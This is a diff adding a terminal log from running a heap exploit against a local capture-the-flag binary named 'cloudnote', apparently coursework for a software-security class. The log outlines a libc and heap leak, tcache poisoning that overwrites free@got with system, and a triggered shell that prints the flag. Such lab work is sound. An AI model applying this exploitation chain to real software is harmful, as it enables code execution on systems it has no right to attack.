@@ -1,0 +1,24 @@
+$ cd _exp2_work/2b_design/src/exp
+$ ./run.sh
+make: Nothing to be done for 'all'.
+[x] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2b_design/src/challenge/cloudnote'
+[+] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2b_design/src/challenge/cloudnote': pid 6039
+[*] allocating chunks
+[*] leaking libc through the unsorted bin
+[+] unsorted fd  = 0x725bcac1ace0
+[+] libc base    = 0x725bcaa00000
+[+] system       = 0x725bcaa50d70
+[*] leaking the heap through tcache safe-linking
+[+] tcache fd    = 0x1a212
+[+] heap base    = 0x1a212000
+[+] C data       = 0x1a2127c0
+[+] D data       = 0x1a2127e0
+[*] poisoning tcache: D->fd = 0x41e202 (target 0x404010)
+[*] popping the real chunk, then writing to the GOT
+[+] free@got(0x404018) -> system
+[*] triggering free("/bin/sh")
+flag{h34p_n0t3_n3v3r_f0rg3t_t0_null_th3_p01nt3r}
+__SHELL_OK__
+
+[+] flag = flag{h34p_n0t3_n3v3r_f0rg3t_t0_null_th3_p01nt3r}
+[*] Stopped process '/mnt/f/软件系统与安全/_exp2_work/2b_design/src/challenge/cloudnote' (pid 6039)
